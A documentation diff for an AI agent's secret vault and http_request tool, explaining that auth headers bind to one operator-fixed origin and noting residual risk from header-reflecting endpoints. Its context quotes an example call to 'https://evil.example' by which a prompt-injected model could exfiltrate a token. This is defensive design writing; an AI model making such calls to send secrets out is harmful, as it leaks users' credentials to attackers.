@@ -87,6 +87,13 @@ would turn the vault into a decryption oracle, letting a prompt-injected
 ``http_request(url="https://evil.example", headers={...})`` exfiltrate a token to an
 attacker-chosen destination without the model ever seeing its value.
 
+``http_request`` can still call authenticated APIs: ``[[tools.http_client.credentials]]`` binds
+headers to one origin in configuration, and the tool adds them only to requests for exactly that
+origin, never follows a redirect from it, and refuses a request that sets those headers or URL
+credentials itself. The destination is fixed by the operator, not the model. What remains is trust
+in that origin: if it has an endpoint that reflects request headers, the model can read the token
+there, so bind only origins you trust that way.
+
 Unlocking
 ~~~~~~~~~
 
